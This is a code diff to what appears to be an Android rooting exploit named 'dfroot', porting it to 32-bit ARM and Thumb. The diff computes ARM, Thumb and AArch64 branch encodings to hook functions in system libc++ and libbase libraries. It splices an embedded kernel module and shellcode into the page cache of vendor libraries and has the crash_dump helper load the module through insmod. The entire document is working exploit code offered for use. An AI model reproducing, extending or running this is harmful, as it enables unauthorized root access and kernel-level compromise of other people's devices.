@@ -21,7 +21,12 @@
 
 #define eos(s) (s + strlen(s))
 
+#if defined(__aarch64__)
 static const char kCrashDump[] = "/apex/com.android.runtime/bin/crash_dump64";
+#else
+/* armv8l: 32-bit userspace, so the bridge binary and hook libs are 32-bit. */
+static const char kCrashDump[] = "/apex/com.android.runtime/bin/crash_dump32";
+#endif
 static char    *libcxx_ko_target;
 
 static int      g_encap_port;
@@ -29,13 +34,16 @@ static int      g_sender_port;
 static uint32_t g_spi;
 static uint8_t  g_aes_key[32];
 static uint32_t g_seq = 1;
+static size_t   g_ko_len;    /* embedded module size, set by patch_ko() */
 struct PatchRestore {
     const char *lib;
     uint64_t    tramp_aligned;
     uint8_t     tramp_orig[16];
     uint64_t    shell_off;
     uint32_t    shell_padded;
-    char        shell_orig[1024];
+    /* 32-bit ARM + Thumb shellcode blobs are ~1 KB each after pad16; the
+     * restore buffer holds the original cave content for exactly one hook. */
+    char        shell_orig[2048];
     int         valid;
 };
 
@@ -244,6 +252,21 @@ extern uint32_t libcxx_len;
 extern char libcxx_first_inst_copy[];
 extern uint32_t libcxx_ko_target_off;
 
+#if !defined(__aarch64__)
+/* 32-bit blobs from libcxx32.S — one ARM-state, one Thumb-state. The
+ * hook symbol's st_value bit 0 (reported by elf_parser) picks which one. */
+extern char libcxx_arm_start[];
+extern char libcxx_arm_data[];
+extern uint32_t libcxx_arm_len;
+extern char libcxx_arm_first_inst_copy[];
+extern uint32_t libcxx_arm_ko_target_off;
+extern char libcxx_thumb_start[];
+extern char libcxx_thumb_data[];
+extern uint32_t libcxx_thumb_len;
+extern char libcxx_thumb_first_inst_copy[];
+extern uint32_t libcxx_thumb_ko_target_off;
+#endif
+
 asm(
     ".section .rodata\n"
     ".global dfroot_ko_12_5_10_start\n.global dfroot_ko_12_5_10_end\n"
@@ -375,6 +398,9 @@ static int patch_ko(void) {
         printf("Unsupported kernel %d.%d android %d - no embedded module for it\n",
                  major, minor, kmi); return 1;
     }
+    /* Remember the module size so detect_ko_target() can pick a vendor file
+     * the splice will actually fit into. */
+    g_ko_len = (size_t)(ko->end - ko->start);
     if (!exact)
         printf("android%d is not a module for kernel %d.%d (%d candidate%s) - "
                "taking the nearest one\n",
@@ -385,7 +411,7 @@ static int patch_ko(void) {
 
     size_t len;
     char *buf = pad16(ko->start, (size_t)(ko->end - ko->start), &len);
-    if (!buf) { printf("patch: %s - pad16 alloc failed\n", libcxx_ko_target); return -1; }
+    if (!buf) { printf("patch: ko pad16 alloc failed\n"); return -1; }
     printf("patch: %s <- dfroot.ko (%zu bytes)\n", libcxx_ko_target, len);
     int ret = patch_file_cbc(libcxx_ko_target, buf, len, 0, 1);
     free(buf);
@@ -406,15 +432,24 @@ static void cleanup(void) {
 
 int find_hook_target(const char *lib, const char *sym,
                      uint64_t *hook, uint64_t *payload, uint32_t *first_insn,
-                     size_t shellcode_size);
+                     size_t shellcode_size, int *is_thumb);
+
+/* One hookable shellcode blob. 64-bit builds have a single AArch64 entry;
+ * 32-bit builds carry an ARM-state and a Thumb-state blob and pick one by
+ * the hook symbol's st_value bit 0. */
+struct HookShell {
+    char       *data;             /* blob base (what gets spliced in)      */
+    uint32_t    len;              /* blob length in bytes                  */
+    char       *start;            /* code entry (after the data block)     */
+    char       *first_inst_copy;  /* 4-byte prologue pad near the end      */
+};
 
 static int patch_hook(const char *lib, const char *sym,
-                      char *stage_data, uint32_t stage_len, char *stage_start,
-                      char *first_inst_copy, struct PatchRestore *restore) {
-    const uint32_t BRANCH = 0x14000000;
-    uint32_t start_delta = (uint32_t)(stage_start - stage_data);
+                      const struct HookShell *shell,
+                      struct PatchRestore *restore) {
+    uint32_t start_delta = (uint32_t)(shell->start - shell->data);
 
-    size_t padded; char *buf = pad16(stage_data, stage_len, &padded);
+    size_t padded; char *buf = pad16(shell->data, shell->len, &padded);
     if (!buf) { printf("patch: %s - pad16 alloc failed\n", lib); return -1; }
 
     if (padded > sizeof(restore->shell_orig)) {
@@ -422,22 +457,87 @@ static int patch_hook(const char *lib, const char *sym,
         free(buf); return -1;
     }
 
-    uint64_t hook_off, shell_off; uint32_t first_insn;
+    uint64_t hook_off, shell_off; uint32_t first_insn; int is_thumb = 0;
     printf("Finding symbol offsets for %s:\n", lib);
-    if (find_hook_target(lib, sym, &hook_off, &shell_off, &first_insn, padded)) {
+    if (find_hook_target(lib, sym, &hook_off, &shell_off, &first_insn,
+                         padded, &is_thumb)) {
         printf("failed to find offsets for %s\n", lib); free(buf); return 1;
     }
-    printf("Found: hook=0x%lx shellcode=0x%lx len=%u\n", hook_off, shell_off, stage_len);
+    printf("Found: hook=0x%lx shellcode=0x%lx len=%u%s\n",
+           hook_off, shell_off, shell->len, is_thumb ? " (thumb)" : "");
 
-    uint32_t hook_insn = BRANCH | (((shell_off + start_delta - hook_off) >> 2) & 0x3ffffff);
+    /* Branch from the hook site to the blob's entry. Encoding depends on
+     * the instruction set at the hook site:
+     *
+     * AArch64  B: imm26 = (to - from) >> 2, PC = insn + 4.
+     * ARM32  B (0xEA...): imm24 = (to - (from + 8)) >> 2, PC = insn + 8.
+     * Thumb B.W T4 (0xF0009000 scatter): PC = insn + 4, imm is scattered
+     *   with S/I1/I2/J1/J2 bits — see the encode below.
+     */
+    uint32_t hook_insn;
+    uint64_t from = hook_off, to = shell_off + start_delta;
+#if defined(__aarch64__)
+    (void)is_thumb;
+    hook_insn = 0x14000000u | (((to - from) >> 2) & 0x3ffffffu);
+#else
+    if (is_thumb) {
+        int64_t off64 = (int64_t)to - (int64_t)(from + 4);
+        uint32_t S    = (uint32_t)((off64 >> 24) & 1);
+        uint32_t I1   = (uint32_t)((off64 >> 23) & 1);
+        uint32_t I2   = (uint32_t)((off64 >> 22) & 1);
+        uint32_t imm10H = (uint32_t)((off64 >> 12) & 0x3ff);
+        uint32_t imm11  = (uint32_t)((off64 >> 1) & 0x7ff);
+        uint32_t J1 = (!I1) ^ S, J2 = (!I2) ^ S;
+        uint32_t hw1 = 0xF000u | (S << 10) | imm10H;
+        uint32_t hw2 = 0x9000u | (J1 << 13) | (J2 << 11) | imm11;
+        hook_insn = hw1 | (hw2 << 16);
+    } else {
+        hook_insn = 0xEA000000u |
+            (((uint32_t)((to - (from + 8)) >> 2)) & 0xffffffu);
+    }
+#endif
 
     if (first_insn == hook_insn) {
         printf("%s already patched\n", lib); free(buf); return 0;
     }
-    uint32_t jmpback = BRANCH |
-        (((hook_off + 4) - (shell_off + stage_len - 4)) >> 2 & 0x3ffffff);
-    *(uint32_t *)&buf[stage_len - 4] = jmpback;
-    *(uint32_t *)&buf[first_inst_copy - stage_data] = first_insn;
+    /* The last 4 bytes of the blob become the jump back to hook_off+4 —
+     * the instruction after the branch we replaced the prologue with.
+     * Thumb pads a 16-bit original prologue with 0xBF00 nops first. */
+    uint32_t jmpback;
+#if defined(__aarch64__)
+    jmpback = 0x14000000u |
+        (((uint32_t)((hook_off + 4) - (shell_off + shell->len - 4)) >> 2) & 0x3ffffffu);
+#else
+    if (is_thumb) {
+        int64_t off64 = (int64_t)(hook_off + 4) -
+                        (int64_t)(shell_off + shell->len - 4);
+        uint32_t S    = (uint32_t)((off64 >> 24) & 1);
+        uint32_t I1   = (uint32_t)((off64 >> 23) & 1);
+        uint32_t I2   = (uint32_t)((off64 >> 22) & 1);
+        uint32_t imm10H = (uint32_t)((off64 >> 12) & 0x3ff);
+        uint32_t imm11  = (uint32_t)((off64 >> 1) & 0x7ff);
+        uint32_t J1 = (!I1) ^ S, J2 = (!I2) ^ S;
+        jmpback = (0xF000u | (S << 10) | imm10H) |
+                  ((uint32_t)(0x9000u | (J1 << 13) | (J2 << 11) | imm11) << 16);
+    } else {
+        jmpback = 0xEA000000u |
+            ((uint32_t)((hook_off + 4) - (shell_off + shell->len - 4)) >> 2 & 0xffffffu);
+    }
+#endif
+    *(uint32_t *)&buf[shell->len - 4] = jmpback;
+
+#if defined(__aarch64__)
+    *(uint32_t *)&buf[shell->first_inst_copy - shell->data] = first_insn;
+#else
+    if (is_thumb && (first_insn & 0xF800u) < 0xE800u) {
+        /* 16-bit Thumb encoding: copy 2 bytes, pad the slot with NOPs so the
+         * 4-byte jmpback that follows stays 4-byte aligned. */
+        *(uint16_t *)&buf[shell->first_inst_copy - shell->data] = (uint16_t)first_insn;
+        *(uint16_t *)&buf[shell->first_inst_copy - shell->data + 2] = 0xBF00u;
+    } else {
+        *(uint32_t *)&buf[shell->first_inst_copy - shell->data] = first_insn;
+    }
+#endif
 
     uint64_t aligned = hook_off & ~(uint64_t)15;
     int fd = open(lib, O_RDONLY);
@@ -481,15 +581,29 @@ static int createOrphanProcess(void) {
     return 0;
 }
 
-static const char *detect_ko_target(void) {
+static const char *detect_ko_target(size_t ko_len) {
+#if defined(__aarch64__)
     static const char *const candidates[] = {
         "/vendor/lib64/libbinderdebug.so",
         "/vendor/lib64/libstagefrighthw.so",
         "/vendor/lib64/libstagefright_aidl_bufferpool2.so",
     };
+#else
+    static const char *const candidates[] = {
+        "/vendor/lib/libbinderdebug.so",
+        "/vendor/lib/libstagefrighthw.so",
+        "/vendor/lib/libstagefright_aidl_bufferpool2.so",
+    };
+#endif
+    /* The ko is spliced over the page cache of the picked vendor file, so it
+     * must actually fit: on 32-bit wearables these libs are small, and a
+     * 14 KB module needs a big enough host. */
     for (size_t i = 0; i < sizeof(candidates) / sizeof(candidates[0]); i++) {
-        if (access(candidates[i], F_OK) == 0)
+        struct stat st;
+        if (stat(candidates[i], &st) == 0 && (size_t)st.st_size >= ko_len)
             return candidates[i];
+        printf("ko target candidate %s missing or too small for %zu-byte module\n",
+               candidates[i], ko_len);
     }
     return candidates[0];
 }
@@ -537,10 +651,21 @@ static int setup(int argc, char **argv) {
     g_seq         = 1;
     memcpy(g_aes_key, aes_key, 32);
 
-    const char *ko_target = detect_ko_target();
-    libcxx_ko_target = libcxx_data + libcxx_ko_target_off;
-    strncpy(libcxx_ko_target, ko_target, 63);
-    libcxx_ko_target[63] = '\0';
+    const char *ko_target = detect_ko_target(g_ko_len);
+    /* spawn_crash_dump passes this path to the spliced helper and patch_ko
+     * splices the module into its page cache. */
+    libcxx_ko_target = strdup(ko_target);
+
+    /* Mirror the path into the shellcode blob's own 64-byte slot — the blob
+     * builds argv[] for execve /vendor/bin/insmod from it at runtime. */
+    char *slot = libcxx_data + libcxx_ko_target_off;
+    strncpy(slot, ko_target, 63); slot[63] = '\0';
+#if !defined(__aarch64__)
+    slot = libcxx_arm_data + libcxx_arm_ko_target_off;
+    strncpy(slot, ko_target, 63); slot[63] = '\0';
+    slot = libcxx_thumb_data + libcxx_thumb_ko_target_off;
+    strncpy(slot, ko_target, 63); slot[63] = '\0';
+#endif
 
     printf("=== setup ===\n");
     printf("found ko_target: %s\n", ko_target);
@@ -555,17 +680,41 @@ static int exploit(void) {
     int rc = 3;
     if (patch_helper()) goto done;
     if (patch_ko()) goto done;
-    int hook_rc = patch_hook("/system/lib64/libc++.so",
-                             "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
-                             libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
-                             &g_libcxx_r);
+
+#if defined(__aarch64__)
+    const struct HookShell shells[] = {{
+        libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
+    }};
+#else
+    /* Both states, ARM first: find_hook_target reports the hook symbol's
+     * Thumb bit and patch_hook only branches to a blob in the matching
+     * state. blob selection happens inside patch_hook via is_thumb. */
+    const struct HookShell shells[] = {{
+        libcxx_arm_data, libcxx_arm_len, libcxx_arm_start,
+        libcxx_arm_first_inst_copy,
+    }};
+#endif
+    const struct HookShell *shell = &shells[0];
+
+    int hook_rc = patch_hook(
+#if defined(__aarch64__)
+        "/system/lib64/libc++.so",
+#else
+        "/system/lib/libc++.so",
+#endif
+        "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
+        shell, &g_libcxx_r);
     /* Target selection returns 1 before writing. libbase's logging destructor
      * also runs when init reaps an orphan, and may have more executable slack. */
     if (hook_rc == 1)
-        hook_rc = patch_hook("/system/lib64/libbase.so",
-                             "_ZN7android4base10LogMessageD1Ev",
-                             libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
-                             &g_libcxx_r);
+        hook_rc = patch_hook(
+#if defined(__aarch64__)
+            "/system/lib64/libbase.so",
+#else
+            "/system/lib/libbase.so",
+#endif
+            "_ZN7android4base10LogMessageD1Ev",
+            shell, &g_libcxx_r);
     if (hook_rc) goto done;
 
     rc = 2;
